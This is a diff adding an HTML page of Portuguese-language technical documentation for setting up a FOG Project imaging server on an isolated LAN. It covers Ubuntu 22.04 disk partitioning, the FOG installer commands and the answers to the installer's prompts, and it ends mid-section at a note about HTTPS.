+        <div class="max-w-4xl mx-auto">
+          <nav class="flex mb-6 text-sm text-gray-500">
+            <a href="#docs" class="nav-link hover:text-indigo-600">Documentações</a>
+            <span class="mx-2">/</span>
+            <span>Documentação FOG PROJECT em LAN</span>
+          </nav>
+
+          <article class="prose max-w-4xl mx-auto">
+            <header class="mb-8">
+              <h1 class="text-3xl md:text-4xl font-bold mb-4">Documentação FOG PROJECT em LAN</h1>
+              <div class="flex items-center text-sm text-gray-500">
+                <span>Publicado em 01 de Junho, 2025</span>
+                <span class="mx-2">•</span>
+                <span>Aprox. 30 minutos de leitura</span>
+                <span class="mx-2">•</span>
+                <span>Documentação Técnica</span>
+              </div>
+            </header>
+
+            <div class="article-actions flex justify-between items-center mb-8 py-4 border-t border-b border-gray-200">
+              <div class="flex items-center space-x-4">
+                <button id="reading-mode-toggle" class="flex items-center text-sm text-gray-500 hover:text-indigo-600">
+                  <i data-lucide="book-open" class="w-4 h-4 mr-1"></i>
+                  Modo leitura
+                </button>
+                <button id="favorite-article" class="favorite-btn flex items-center text-sm text-gray-500 hover:text-yellow-500" data-article-id="docs-fog">
+                  <i data-lucide="star" class="w-4 h-4 mr-1"></i>
+                  Favoritar
+                </button>
+              </div>
+              <div class="flex items-center space-x-2">
+                <button class="social-share-btn text-gray-500 hover:text-blue-600" data-network="twitter">
+                  <i class="fab fa-twitter"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-blue-800" data-network="linkedin">
+                  <i class="fab fa-linkedin"></i>
+                </button>
+                <button class="social-share-btn text-gray-500 hover:text-gray-800" data-network="copy">
+                  <i data-lucide="link" class="w-4 h-4"></i>
+                </button>
+              </div>
+            </div>
+
+
+
+
+            <div class="id-container">
+
+
+
+
+
+
+              <div class="id-content">
+                <table class="id-table">
+                  <tbody>
+                    <tr>
+                      <td><strong>Autor</strong></td>
+                      <td>Felipe Antonio Lima Mota</td>
+                    </tr>
+                    <tr>
+                      <td><strong>Data</strong></td>
+                      <td>01/06/2025</td>
+                    </tr>
+                    <tr>
+                      <td><strong>Versão</strong></td>
+                      <td>1.0.0</td>
+                    </tr>
+                    <tr>
+                      <td><strong>Repositório</strong></td>
+                      <td><a href="https://github.com/flfelipelima" target="_blank" rel="noopener"><i class="fab fa-github"></i> GitHub</a></td>
+                    </tr>
+                    <tr>
+                      <td><strong>Créditos</strong></td>
+                      <td><a href="https://github.com/FOGProject/fogproject" target="_blank" rel="noopener"><i class="fas fa-external-link-alt"></i> FOGProject</a></td>
+                    </tr>
+                  </tbody>
+                </table>
+              </div>
+
+
+            </div>
+
+            <h2 id="Sobre-o-Projeto"><strong>Sobre o Projeto</strong></h2>
+            <p>📌 <strong>Objetivo</strong>:<br>
+              Este projeto documenta a implementação completa do FOG Project em uma rede local (LAN) isolada. O FOG Project é uma solução gratuita e open source utilizada para clonagem, implantação e gerenciamento de sistemas operacionais via rede, ideal para ambientes com múltiplos computadores, como laboratórios, escolas e departamentos de TI. A configuração proposta neste guia visa otimizar desempenho, garantir padronização das máquinas e permitir a reinstalação rápida de sistemas, mesmo sem acesso à internet externa, utilizando Ubuntu 22.04 LTS e múltiplos discos para organização e armazenamento de imagens.</p>
+            <p>🔧 <strong>Tecnologias</strong>:</p>
+            <ul>
+              <li>FOG Project</li>
+              <li>Ubuntu Server 22.04 LTS</li>
+              <li>ISC DHCP Server</li>
+              <li>NFS/TFTP</li>
+            </ul>
+            <hr>
+            <h3 id="Como-usar-este-documento"><strong>Como usar este documento</strong></h3>
+            <ul>
+              <li>Seções numeradas para referência rápida.</li>
+              <li>Imagens e tabelas ilustram configurações críticas.</li>
+              <li>Problemas e soluções destacados em ▶️ Destaque.</li>
+            </ul>
+            <hr>
+            <div class="bg-blue-50 p-4 rounded-lg my-6">
+              <div class="flex">
+                <div class="flex-shrink-0">
+                  <i data-lucide="pen-square" class="w-5 h-5 text-blue-400"></i>
+                </div>
+                <div class="ml-3">
+                  <h3 class="text-sm font-medium text-blue-800">Nota do Autor</h3>
+                  <div class="mt-2 text-sm text-blue-700">
+                    <p>Documentação criada para fins de replicação e manutenção do ambiente. Contato: mota.felipelima@gmail.com</p>
+                  </div>
+                </div>
+              </div>
+            </div>
+            <hr>
+            <h1 id="📑-Sumário">📑 Sumário</h1>
+            <h2 id="1-FOG-Project---Apresentação">1. FOG Project - Apresentação</h2>
+            <ul>
+              <li>1.1 O que é o FOG Project?</li>
+              <li>1.2 Como funciona?</li>
+              <li>1.3 Ambiente e Premissas</li>
+              <li>1.4 Servidor e Sistema Operacional</li>
+              <li>1.5 Interfaces de Rede</li>
+              <li>1.6 Estrutura da Rede Isolada</li>
+              <li>1.7 Interface de Administração Web</li>
+            </ul>
+            <h2 id="2-Preparação">2. Preparação</h2>
+            <ul>
+              <li>2.1 Criação do Pendrive Bootável</li>
+              <li>2.2 Instalação do Ubuntu
+                <ul>
+                  <li>2.2.1 Pré-instalação</li>
+                  <li>2.2.2 Processo de Instalação
+                    <ul>
+                      <li>Disco 1 – Sistema Operacional</li>
+                      <li>Disco 2 – Imagens</li>
+                      <li>Disco 3 – Imagens adicionais</li>
+                    </ul>
+                  </li>
+                </ul>
+              </li>
+            </ul>
+            <h2 id="3-Atualizar-o-Sistema-Operacional">3. Atualizar o Sistema Operacional</h2>
+            <h2 id="4-Instalação-do-FOG">4. Instalação do FOG</h2>
+            <ul>
+              <li>4.1 Início da Instalação</li>
+              <li>4.2 Tabela: Respostas</li>
+              <li>4.3 Continuação das Perguntas</li>
+              <li>4.4 Observação – Permission Denied</li>
+              <li>4.5 Pós-instalação do FOG</li>
+              <li>4.6 Configuração do Netplan</li>
+            </ul>
+            <h2 id="5-Ajuste-do-Arquivo-fogsettings">5. Ajuste do Arquivo .fogsettings</h2>
+            <ul>
+              <li>5.1 Atualização dos IPs</li>
+              <li>5.2 Configuração do TFTP
+                <ul>
+                  <li>5.3.1 O que é TFTP</li>
+                  <li>5.3.2 Como funciona o TFTP?</li>
+                  <li>5.3.3 Ajuste Manual no TFTP</li>
+                </ul>
+              </li>
+            </ul>
+            <h2 id="6-Configuração-do-ISC-DHCP-Server">6. Configuração do ISC DHCP Server</h2>
+            <ul>
+              <li>6.1 O que é o ISC DHCP Server?</li>
+              <li>6.2 O que o DHCP faz?</li>
+              <li>6.3 Configuração do Serviço DHCP</li>
+            </ul>
+            <h2 id="7-Reiniciar-Serviços-Essenciais">7. Reiniciar Serviços Essenciais</h2>
+            <h2 id="8-Gerenciamento-de-Armazenamento">8. Gerenciamento de Armazenamento</h2>
+            <ul>
+              <li>8.1 O que são Storage Nodes</li>
+              <li>8.2 Como adicionar HDs</li>
+              <li>8.3 Configuração do Node Principal</li>
+              <li>8.4 Configuração do Disco 2</li>
+            </ul>
+            <h2 id="9-Problemas-e-Soluções-no-FOG-Project">9. Problemas e Soluções no FOG Project</h2>
+            <ul>
+              <li>9.1 Erro de Certificado HTTPS</li>
+              <li>9.2 Erro “Permission Denied” – NFS
+                <ul>
+                  <li>9.2.1 Verificar /etc/exports</li>
+                  <li>9.2.2 Permissões da pasta</li>
+                  <li>9.2.3 Verificar o NFS</li>
+                  <li>9.2.4 Teste o acesso NFS</li>
+                  <li>9.2.5 Subpastas obrigatórias</li>
+                  <li>9.2.6 Configuração no painel</li>
+                  <li>9.2.7 Checklist Final</li>
+                  <li>9.2.8 Reinicie os serviços</li>
+                </ul>
+              </li>
+              <li>9.3 Porta do Switch Limitada a 100 Mbps
+                <ul>
+                  <li>9.3.1 Identificação do problema</li>
+                  <li>9.3.2 Causas comuns</li>
+                  <li>9.3.3 Cabos inadequados</li>
+                  <li>9.3.4 Dispositivos limitados</li>
+                  <li>9.3.5 Problemas no conector RJ45</li>
+                  <li>9.3.6 Configuração manual</li>
+                  <li>9.3.7 Como testar e corrigir</li>
+                </ul>
+              </li>
+            </ul>
+
+            <h2 id="1-FOG-Project---Apresentação14">1. FOG Project - Apresentação</h2>
+            <h3 id="11-O-que-é-o-FOG-Project">1.1 O que é o FOG Project?</h3>
+            <p>O FOG Project é uma ferramenta gratuita e de código aberto usada para a <strong>clonagem e gerenciamento de sistemas operacionais</strong> em computadores via rede. Ele é amplamente utilizado em ambientes que possuem muitos computadores, como escolas, universidades, laboratórios de informática e empresas, onde é necessário instalar ou restaurar sistemas operacionais de forma rápida e padronizada.</p>
+            <img src="https://hackmd.io/_uploads/rJeFVOimle.png" alt="Dashboard FOG Project">
+            <em><strong>Fig. 1</strong> Dashboard - Tela incial do Fog Project</em>
+
+            <h3 id="12-Como-funciona">1.2 Como funciona?</h3>
+            <p>O FOG opera com base em um modelo <strong>cliente-servidor</strong>. Em um cenário típico, você tem:</p>
+            <ul>
+              <li>Um servidor FOG instalado em uma máquina com Linux armazena as imagens de sistema operacional e controla o processo de clonagem.</li>
+              <li>Vários computadores (clientes) irão receber as imagens.</li>
+              <li>Um switch de rede conecta fisicamente todos os dispositivos na mesma rede local.</li>
+            </ul>
+            <img src="https://hackmd.io/_uploads/BJSOm4fXex.png" alt="Fluxograma de Rede FOG">
+            <em><strong>Fig. 2</strong> Fluxograma - Configuração de Rede com Servidor FOG</em>
+            <p>Os computadores clientes são configurados para fazer boot via PXE (um recurso da BIOS/UEFI que permite iniciar o sistema pela rede). Quando esses clientes são ligados, eles se conectam ao servidor FOG, carregam um sistema leve via rede, e executam as tarefas designadas, como capturar uma imagem do disco ou restaurar uma imagem previamente criada.</p>
+            <img src="https://hackmd.io/_uploads/SytNN4Gmlx.png" alt="Ciclo de Boot PXE">
+            <em><strong>Fig. 3</strong> Gráfico - Ciclo de Boot PXE</em>
+            <p><strong>Vantagens</strong></p>
+            <ul>
+              <li><strong>Gratuito e open source:</strong> sem custos de licença.</li>
+              <li><strong>Economia de tempo:</strong> ideal para restaurar dezenas ou centenas de PCs rapidamente.</li>
+              <li><strong>Padronização:</strong> garante que todos os computadores usem a mesma configuração.</li>
+              <li><strong>Controle centralizado:</strong> tudo é feito a partir de um painel acessível pelo navegador.</li>
+            </ul>
+
+            <h3 id="13-Ambiente-e-Premissas">1.3. Ambiente e Premissas</h3>
+            <p>Este documento tem por <strong>objetivo</strong> descrever a configuração de um servidor FOG Project operando em uma <strong>rede local (LAN)</strong> <strong>isolada</strong>, destinada à captura e implantação de imagens de sistemas operacionais em estações de trabalho. A solução é especialmente útil em ambientes sem acesso à internet, como laboratórios acadêmicos, oficinas de manutenção ou setores de TI com restrições de conectividade externa.</p>
+            <ul>
+              <li><strong>Servidor FOG</strong>: Ubuntu Desktop 22.04 LTS</li>
+              <li><strong>Interface de rede principal</strong>: <code>enp0s</code>, IP fixo <code>192.168.0.100</code></li>
+              <li><strong>Interface Wi-Fi</strong>: <code>wlp0s</code> (usada só durante instalação)</li>
+              <li><strong>Rede isolada (LAN)</strong>: Faixa <code>192.168.0.0/24</code>, sem gateway</li>
+              <li><strong>Faixa DHCP</strong>: <code>192.168.0.10 → 192.168.0.254</code></li>
+              <li><strong>WebUI</strong>: <a href="http://192.168.0.100/fog/management">http://192.168.0.100/fog/management</a></li>
+            </ul>
+
+            <h3 id="14-Servidor-e-Sistema-Operacional">1.4 Servidor e Sistema Operacional</h3>
+            <p>O servidor utilizado na implementação é o <strong>Ubuntu Desktop 22.04 LTS</strong>, o qual oferece estabilidade, suporte e compatibilidade. O ambiente gráfico foi mantido para facilitar operações administrativas locais, como testes de rede, monitoramento de discos e execução de tarefas via terminal.</p>
+
+            <h3 id="15-Interfaces-de-Rede">1.5 Interfaces de Rede</h3>
+            <p>A máquina em questão possui duas interfaces de rede, sendo elas:</p>
+            <p><strong>Interface cabeada principal:</strong> <code>enp0s</code>, configurada com endereço <strong>IP fixo</strong> <code>192.168.0.100</code>. Esta interface é responsável pela comunicação com os dispositivos clientes na LAN isolada e deve ser <strong>priorizada</strong> na configuração dos serviços DHCP e TFTP.</p>
+            <p><strong>Interface sem fio (Wi-Fi):</strong> <code>wlp0s</code>, utilizada exclusivamente durante a instalação inicial do sistema e do FOG Project, com o objetivo de baixar pacotes e atualizações. Após a conclusão da instalação, esta interface foi <strong>desativada</strong> para evitar conflitos de roteamento ou atribuição de IPs via DHCP externo.</p>
+
+            <h3 id="16-Estrutura-da-Rede-Isolada">1.6 Estrutura da Rede Isolada</h3>
+            <p>A rede LAN foi projetada para operar de forma autônoma e sem dependência de conexão com a internet, seguindo a faixa de endereçamento <code>192.168.0.0/24</code>. O servidor FOG desempenha múltiplas funções, incluindo:</p>
+            <p>➡️ Servidor <strong>DHCP</strong> (atribuindo IPs na faixa de <code>192.168.0.100</code> a <code>192.168.0.254</code>);<br>
+              ➡️ Servidor <strong>TFTP</strong> (responsável pelo envio de arquivos PXE);<br>
+              ➡️ Servidor <strong>NFS</strong> (armazenamento e compartilhamento de imagens).</p>
+
+            <h3 id="17-Interface-de-Administração-Web">1.7 Interface de Administração Web</h3>
+            <p>Após a instalação e inicialização dos serviços, o gerenciamento do FOG Server é realizado através da interface WebUI, acessível pelo seguinte endereço:</p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">http://192.168.0.100/fog/management</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+            <p>Essa interface permite o controle completo dos hosts cadastrados, imagens de sistema, tarefas de captura e implantação, além da configuração de usuários, grupos e plugins adicionais.</p>
+
+            <hr>
+
+            <h2 id="2-Preparação22"><strong>2 Preparação</strong></h2>
+            <h3 id="21-Criação-do-Pendrive">2.1 Criação do Pendrive</h3>
+            <p><strong>Requisitos</strong><br>
+              ➡️ Um pendrive com mínimo 8 GB<br>
+              ➡️ Imagem ISO do Ubuntu 22.04.5 LTS: <a href="https://old-releases.ubuntu.com/releases/22.04.4/ubuntu-22.04.4-desktop-amd64.iso">https://old-releases.ubuntu.com/releases/22.04.4/ubuntu-22.04.4-desktop-amd64.iso</a><br>
+              ➡️ Rufus: <a href="https://rufus.ie/pt_BR/">https://rufus.ie/pt_BR/</a></p>
+            <p><strong>Criação do Pendrive Bootável (usando o Rufus)</strong></p>
+            <ol>
+              <li>Insira o pendrive.</li>
+              <li>Abra o Rufus</li>
+              <li>Em “Dispositivo”, selecione seu pendrive.</li>
+              <li>Em “Selecionar imagem”, escolha a ISO do Ubuntu 22.04.5.</li>
+              <li>Em “Esquema de partição”, escolha:</li>
+              <li>MBR para BIOS/Legacy.</li>
+              <li>GPT para UEFI.</li>
+              <li>Sistema de arquivos: FAT32 (padrão).</li>
+              <li>Clique em “Iniciar”.</li>
+              <li>Aceite a opção para gravar no modo ISO (se solicitado).</li>
+              <li>Aguarde a conclusão e ejete o pendrive com segurança.</li>
+            </ol>
+
+            <h3 id="22-Instalação-do-Ubuntu"><strong>2.2 Instalação do Ubuntu</strong></h3>
+            <p>Neste projeto vamos instalar a versão do Ubuntu 22.04.5 LTS, utilizamos 2 HDs de 1TB (para as imagens) cada e 1 NVME de 512gb (para o sistema), o foco é configurar o particionamento dos discos de forma adequada para desempenho e organização, especialmente considerando que o FOG trabalha com imagens de disco e pode exigir bastante espaço.</p>
+
+            <h3 id="221-Pré-instalação-do-Ubuntu"><strong>2.2.1 Pré instalação do Ubuntu</strong></h3>
+            <p><strong>Modo BIOS/UEFI:</strong> defina no BIOS para UEFI.<br>
+              <strong>Boot pelo pendrive:</strong> insira o pendrive com o Ubuntu 22.04.5 LTS e inicie a instalação.
+            </p>
+
+            <h3 id="222-Processo-de-Instalação-do-Ubuntu-22044"><strong>2.2.2 Processo de Instalação do Ubuntu 22.04.4</strong></h3>
+
+
+            <h4><b>Etapa 1 - Escolher idioma</b></h4>
+            <blockquote>
+              <p>Selecione <b>Português (Brasil)</b>.<br>
+                Clique em <b>Instalar o Ubuntu</b>.</p>
+            </blockquote>
+            <img src="https://hackmd.io/_uploads/H1PfJWySle.png" alt="Captura de tela 2025-06-29 145833">
+
+            <h4><b>Etapa 2 - Layout do teclado</b></h4>
+            <blockquote>
+              <p>Selecione o seu layout (ex: <b>Português (Brasil - ABNT2)</b>).<br>
+                Clique em <b>Continuar</b>.</p>
+            </blockquote>
+            <img src="https://hackmd.io/_uploads/rJlLlZyrex.png" alt="Captura de tela 2025-06-29 150252">
+
+            <h4><b>Etapa 3 - Tipo de instalação</b></h4>
+            <p>Escolha uma das opções:</p>
+            <ul>
+              <li><b>Instalação normal</b> (com navegador, apps de escritório, etc).</li>
+              <li><b>Instalação mínima</b> (mais leve, apenas o básico).</li>
+              <li>Clique em <b>Continuar</b>.</li>
+            </ul>
+            <img src="https://hackmd.io/_uploads/rkD5xb1Hee.png" alt="Captura de tela 2025-06-29 150558">
+
+            <h4><b>Etapa 4 - Particionamento</b></h4>
+            <ul>
+              <li><b>Escolha a opção avançada</b></li>
+              <li>Clique em Continuar</li>
+            </ul>
+            <img src="https://hackmd.io/_uploads/BkaFZWkHlg.png" alt="Captura de tela 2025-06-29 150933">
+            <h4><b>Etapa 5 - Confirmar alterações</b></h4>
+            <ul>
+              <li><b>Confirme a escrita no disco (partições, formatação).</b></li>
+              <li>Clique em Continuar.</li>
+            </ul>
+
+
+
+            <h4><strong>Configuração do Disco 1 (/dev/nvme0n1) – Sistema Operacional</strong></h4>
+            <p>Se o seu projeto contar com 2 TB de armazenamento adicional e um NVMe de 512 GB, utilize a tabela abaixo como referência de particionamento. Caso contrário, adapte os valores conforme a sua infraestrutura e necessidade.</p>
+            <p>Selecione o disco <strong>NVMe de 512 GB</strong> (identificado como /dev/nvme0n1. Ele será usado exclusivamente para o <strong>sistema Ubuntu e o FOG Server</strong>.</p>
+            <ol>
+              <li>Clique em <strong>“Nova Tabela de Partição”</strong> (isso apagará todo o conteúdo do disco).</li>
+              <li>Com o espaço livre, crie as seguintes partições:</li>
+            </ol>
+            <img src="https://hackmd.io/_uploads/BkbI0-ySgl.png" alt="Particionamento de disco no Ubuntu">
+            <div class="bg-blue-50 p-4 rounded-lg my-6">
+              <p>💡 <em>Esta tabela assume que o sistema está sendo instalado em modo UEFI. Caso utilize BIOS/Legacy, <strong>não crie a partição EFI</strong> e inicie direto com a raiz (<code>/</code>).</em></p>
+            </div>
+            <table>
+              <thead>
+                <tr>
+                  <th>Tamanho</th>
+                  <th>Tipo</th>
+                  <th>Sistema</th>
+                  <th>Ponto de Montagem</th>
+                  <th>Observações</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>512 MB</td>
+                  <td>Primária</td>
+                  <td>FAT32</td>
+                  <td><em>(sem ponto)</em></td>
+                  <td>Tipo EFI (<code>/boot/efi</code>) – obrigatório no UEFI</td>
+                </tr>
+                <tr>
+                  <td>50 GB</td>
+                  <td>Lógica</td>
+                  <td>ext4</td>
+                  <td><code>/</code></td>
+                  <td>Raiz do sistema</td>
+                </tr>
+                <tr>
+                  <td>8 GB</td>
+                  <td>Lógica</td>
+                  <td>swap</td>
+                  <td><em>(sem ponto)</em></td>
+                  <td>Área de troca (Swap)</td>
+                </tr>
+                <tr>
+                  <td>100 GB</td>
+                  <td>Lógica</td>
+                  <td>ext4</td>
+                  <td><code>/var</code></td>
+                  <td>Ideal para cache, logs e bancos de dados</td>
+                </tr>
+                <tr>
+                  <td>Restante (~350 GB)</td>
+                  <td>Lógica</td>
+                  <td>ext4</td>
+                  <td><em>(não atribuído)</em></td>
+                  <td>Reservado para expansão futura ou backups</td>
+                </tr>
+              </tbody>
+            </table>
+            <div class="bg-yellow-50 p-4 rounded-lg my-6">
+              <p>⚠️ <strong>Atenção – Partição EFI ausente</strong></p>
+              <p>Durante a instalação, pode surgir a seguinte mensagem:</p>
+              <div class="code-block-wrapper">
+                <pre><code>Go back to the menu and resume partitioning?
+No EFI System Partition was found.
+This system will likely not be able to boot successfully, and the installation process may fail.
+Please go back and add an EFI System Partition, or continue at your own risk.</code></pre>
+              </div>
+              <img src="https://hackmd.io/_uploads/H1-IBM1rgg.jpg" alt="Aviso de partição EFI ausente">
+              <p>Isso indica que <strong>não foi criada uma partição EFI</strong>, essencial para sistemas que utilizam <strong>UEFI</strong> (como a maioria dos computadores atuais).</p>
+              <p>✅ <strong>Solução rápida:</strong></p>
+              <ol>
+                <li>Clique em <strong>Voltar</strong>.</li>
+                <li>Localize a partição de <strong>512 MB FAT32</strong> já criada.</li>
+                <li>Edite essa partição e altere o tipo para: <code>Sistema EFI</code>.</li>
+                <li>Confirme, salve e continue a instalação normalmente.</li>
+              </ol>
+            </div>
+
+            <hr>
+            <h4><strong>Configuração do Disco 2 (<code>/dev/sda</code>) – Armazenamento Principal de Imagens</strong></h4>
+            <p>Esse disco será utilizado como <strong>node principal</strong> do FOG (pasta <code>/images</code>).</p>
+            <ol>
+              <li>Selecione o disco <code>/dev/sda</code>.</li>
+              <li>Crie uma nova tabela de partição.</li>
+              <li>Depois, crie a seguinte partição:</li>
+            </ol>
+            <table>
+              <thead>
+                <tr>
+                  <th>Tamanho</th>
+                  <th>Tipo</th>
+                  <th>Sistema</th>
+                  <th>Ponto de Montagem</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>1000 GB</td>
+                  <td>Primária</td>
+                  <td>ext4</td>
+                  <td><code>/images</code></td>
+                </tr>
+              </tbody>
+            </table>
+
+            <hr>
+            <h4><strong>Configuração do Disco 3 (<code>/dev/sdb</code>) – Armazenamento Secundário de Imagens</strong></h4>
+            <p>Esse disco funcionará como armazenamento adicional para o FOG, montado em <code>/images2</code>.</p>
+            <ol>
+              <li>Selecione o disco <code>/dev/sdb</code>.</li>
+              <li>Crie uma nova tabela de partição.</li>
+              <li>Crie a partição abaixo:</li>
+            </ol>
+            <table>
+              <thead>
+                <tr>
+                  <th>Tamanho</th>
+                  <th>Tipo</th>
+                  <th>Sistema</th>
+                  <th>Ponto de Montagem</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>1000 GB</td>
+                  <td>Primária</td>
+                  <td>ext4</td>
+                  <td><code>/images2</code></td>
+                </tr>
+              </tbody>
+            </table>
+
+            <hr>
+            <h3>🧠 Observações Finais</h3>
+            <ul>
+              <li>O sistema foi estruturado de forma a <strong>isolar o SO e os dados</strong>, otimizando desempenho e segurança.</li>
+              <li>Os pontos de montagem <code>/images</code> e <code>/images2</code> serão configurados posteriormente como <strong>Storage Nodes</strong> no painel do FOG.</li>
+              <li>A separação da pasta <code>/var</code> previne que o sistema fique sem espaço por logs ou bancos de dados em uso contínuo.</li>
+            </ul>
+
+            <h4><b>Etapa 6 - Fuso horário</b></h4>
+            <img src="https://hackmd.io/_uploads/ByqpCbyrll.png" alt="Captura de tela 2025-06-29 160629">
+            <blockquote>
+              <p>Escolha sua cidade (ex: <b>São Paulo</b>).<br>
+                Clique em <b>Continuar</b>.</p>
+            </blockquote>
+
+            <h4><b>Etapa 7 - Criar usuário</b></h4>
+            <img src="https://hackmd.io/_uploads/S1yS1z1Bxx.png" alt="Captura de tela 2025-06-29 160802">
+            <blockquote>
+              <p><b>Seu nome</b><br>
+                <b>Nome do computador</b><br>
+                <b>Nome de usuário</b><br>
+                <b>Senha</b> (digite duas vezes)
+              </p>
+            </blockquote>
+            <p>Clique em <b>Continuar</b>.</p>
+
+            <h4><b>Etapa 8 - Aguardar instalação</b></h4>
+            <img src="https://hackmd.io/_uploads/HyH8yfJHxg.png" alt="Captura de tela 2025-06-29 160824">
+            <blockquote>
+              <p>O Ubuntu será instalado.<br>
+                Aguarde o processo (pode levar de <b>5 a 15 minutos</b>).</p>
+            </blockquote>
+
+            <h4><b>Etapa 9 - Finalizar</b></h4>
+            <blockquote>
+              <p>Após a instalação, clique em <b>Reiniciar agora</b>.<br>
+                <b>Remova o pendrive</b> quando for solicitado.
+              </p>
+            </blockquote>
+
+            <h2 id="3-Atualizar-o-Sistema-Operacional31"><strong>3 Atualizar o Sistema Operacional</strong></h2>
+            <p>É fundamental manter o SO atualizado para garantir a segurança, estabilidade e desempenho do servidor onde o FOG será instalado. Atualizações incluem correções de vulnerabilidades, melhorias de desempenho, suporte a novos hardwares e softwares, além de ajustes que evitam conflitos e falhas durante a execução de serviços críticos.</p>
+            <p>Para atualizar o sistema no Ubuntu, utilizamos o seguinte comando:</p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">sudo apt update && sudo apt upgrade -y</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+            <img src="https://hackmd.io/_uploads/Hk6amwiXxl.png" alt="Atualização do sistema via terminal">
+            <em><strong>Fig. 4</strong> Instalação das atualizações</em>
+
+            <h2 id="4-Instalação-do-FOG32">4. Instalação do FOG</h2>
+            <h3 id="41-Início-da-Instalação">4.1 Início da Instalação</h3>
+            <p><strong>Etapa 1 - Instalação do GIT:</strong></p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">sudo apt install -y git</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+            <p><strong>Etapa 2 - Executar o instalador do FOG:</strong></p>
+            <div class="code-block-wrapper">
+              <pre><code class="language-bash">git clone https://github.com/FOGProject/fogproject.git # baixar o repositório
+cd fogproject/bin # entrar no diretório
+sudo ./installfog.sh # instalação do fog</code></pre>
+              <button class="copy-btn">Copiar</button>
+            </div>
+            <blockquote>
+              <p>Durante a instalação, ele detectará a pasta /images. Se quiser usar a outra unidade também, poderá configurar posteriormente.</p>
+            </blockquote>
+
+            <figure>
+              <img src="https://hackmd.io/_uploads/SJ7VwYiXxx.png" alt="Captura de tela de 2025-06-06 12-08-36">
+              <figcaption><strong>Fig. 5</strong> Instalação - Tela inicial de instalação do FOG</figcaption>
+            </figure>
+
+            <figure>
+              <img src="https://hackmd.io/_uploads/Bkxpbcsmgl.png" alt="Captura de tela de 2025-06-06 12-14-13">
+              <figcaption><strong>Fig. 6</strong> Instalação - Parte 1</figcaption>
+            </figure>
+
+            <figure>
+              <img src="https://hackmd.io/_uploads/r1xTb9o7xl.png" alt="Captura de tela de 2025-06-06 12-15-09">
+              <figcaption><strong>Fig. 7</strong> Instalação - Parte 2</figcaption>
+            </figure>
+
+            <figure>
+              <img src="https://hackmd.io/_uploads/SJyUfcjQlg.png" alt="Captura de tela de 2025-06-06 12-15-26">
+              <figcaption><strong>Fig. 8</strong> Instalação - Parte 3</figcaption>
+            </figure>
+
+            <figure>
+              <img src="https://hackmd.io/_uploads/BJ1UGqimee.png" alt="Captura de tela de 2025-06-06 12-21-50">
+              <figcaption><strong>Fig. 9</strong> Instalação - Parte 4</figcaption>
+            </figure>
+
+            <figure>
+              <img src="https://hackmd.io/_uploads/r1gLM9iQgg.png" alt="Captura de tela de 2025-06-06 12-21-57">
+              <figcaption><strong>Fig. 10</strong> Instalação - Parte 5</figcaption>
+            </figure>
+
+            <h3>4.2 Tabela: Respostas à Instalação do FOG Project (LAN Isolada)</h3>
+            <table>
+              <thead>
+                <tr>
+                  <th>Pergunta</th>
+                  <th>Resposta</th>
+                  <th>Observação Técnica</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>What type of installation would you like to do?</td>
+                  <td><code>2) Normal Server</code></td>
+                  <td>Instalação padrão para PXE + DHCP + TFTP</td>
+                </tr>
+                <tr>
+                  <td>Would you like to change the default network interface? [Y/N]</td>
+                  <td><code>N</code></td>
+                  <td>Interface <code>enp0s31f6</code>*</td>
+                </tr>
+                <tr>
+                  <td>Would you like to setup a router address for the DHCP server? [Y/N]</td>
+                  <td><code>Y</code></td>
+                  <td>Mesmo sem acesso externo, define-se o IP do próprio FOG como gateway</td>
+                </tr>
+                <tr>
+                  <td>What is the IP address to be used for the router on the DHCP server?</td>
+                  <td><code>192.168.0.100</code></td>
+                  <td>IP fixo do servidor FOG</td>
+                </tr>
+                <tr>
+                  <td>Would you like DHCP to handle DNS? [Y/N]</td>
+                  <td><code>Y</code></td>
+                  <td>Para ambientes isolados, o FOG atua também como DNS local (mock)</td>
+                </tr>
+                <tr>
+                  <td>What DNS address should DHCP allow?</td>
+                  <td><code>192.168.0.100</code></td>
+                  <td>O próprio servidor como DNS</td>
+                </tr>
+                <tr>
+                  <td>Would you like to enable HTTPS on your FOG server? [y/N]</td>
+                  <td>recomendo<code>Y</code></td>
+                  <td>Não necessário em rede interna isolada</td>
+                </tr>
+                <tr>
+                  <td>Are you sure you wish to continue? [Y/N]</td>
+                  <td><code>Y</code></td>
+                  <td>Confirmação final para iniciar a instalação</td>
+                </tr>
+              </tbody>
+            </table>
+
+            <h3>4.3 Continuação das Perguntas da Instalação</h3>
+            <table>
+              <thead>
+                <tr>
+                  <th>Pergunta</th>
+                  <th>Resposta</th>
+                  <th>Observação Técnica</th>
+                </tr>
+              </thead>
+              <tbody>
+                <tr>
+                  <td>Would you like to install the additional language packs? [Y/n]</td>
+                  <td>N</td>
+                  <td>Não necessário em ambientes restritos ou sem conexão com a internet</td>
+                </tr>
+                <tr>
+                  <td>Would you like to enable secure HTTPS on your FOG server? [y/N]</td>
+                  <td>Y</td>
+                  <td>Ativação do suporte HTTPS. Exige configuração de certificado.</td>
+                </tr>
+                <tr>
+                  <td>Which hostname would you like to use? Currently is: fog-Precision-3660</td>
+                  <td>-</td>
+                  <td>Nome padrão do host (pode ser personalizado)</td>
+                </tr>
+                <tr>
+                  <td>Would you like to change it? If you are not sure, select No. [y/N]</td>
+                  <td>N</td>
+                  <td>Mantido o hostname padrão durante a instalação</td>
+                </tr>
+                <tr>
+                  <td>Are you ok with sending this information? [Y/n]</td>
+                  <td>N</td>
+                  <td>Recusado o envio de informações estatísticas (nome e versão do SO e versão do FOG)</td>
+                </tr>
+              </tbody>
+            </table>
+
+            <div class="observation">
+              <p>Observação sobre: <strong>Would you like to enable HTTPS on your FOG server? [y/N] → N</strong></p>
